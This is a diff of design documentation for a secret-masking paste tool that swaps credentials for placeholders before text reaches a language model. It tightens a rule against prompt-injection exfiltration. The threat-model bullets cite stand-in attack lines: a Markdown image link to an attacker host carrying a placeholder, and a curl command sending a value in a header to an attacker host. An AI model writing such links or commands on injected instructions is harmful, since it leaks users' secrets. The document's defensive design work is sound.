@@ -8,7 +8,7 @@ back. Off until the user switches it on.
 
 [`Sources/ClipKnotCore/SafePaste`](../Sources/ClipKnotCore/SafePaste) is one engine for every
 platform. It uses no macOS framework, so [`portable/`](../portable) builds the same files for Linux
-and WebAssembly. The browser extension and the Windows guard run the WebAssembly build.
+and WebAssembly. The browser extension runs the WebAssembly build.
 
 - **Placeholder**: `CK_<LABEL>_<N>_<TAG>`, such as `CK_GITHUB_TOKEN_1_K7QXR`. A plain identifier
   survives Markdown, JSON, shell and a language model. The random tag makes an invented or
@@ -19,10 +19,15 @@ and WebAssembly. The browser extension and the Windows guard run the WebAssembly
   either fails, nothing is handed out (`blocked`).
 - **Restore** needs label, number and tag to agree, with nothing glued on. Anything else stays as it
   is and is reported: a missing value can be seen, a wrong one cannot.
-- **Links**: a value is not put into a web address whose host the user never named next to a secret
-  (`withheld`). Otherwise an injected instruction could have a model write
-  `![](https://attacker/?k=CK_…)`.
-- **Vault**: values with their placeholders, kept by the host (Keychain, DPAPI, browser memory),
+- **Links**: a value is not put into an address unless the user sent a secret to that host before: in
+  the address itself, or on the same line (`withheld`). Local hosts and the API hosts of the
+  provider of a key are exempt. Otherwise an injected instruction could have a model write
+  `![](https://attacker/?k=CK_…)`. Addresses are read as a browser reads them, so `https:evil.io`,
+  entities and line breaks inside do not help. Quoting an answer never makes its hosts known.
+- **Not covered by the link rule**: a command that sends a value elsewhere than in an address, such
+  as `curl -H "X: CK_…" https://attacker`. It would also hit every honest call an assistant writes.
+  Read a command before you run it.
+- **Vault**: values with their placeholders, kept by the host (Keychain, browser memory),
   forgotten after 7 days without use.
 
 ## JSON protocol
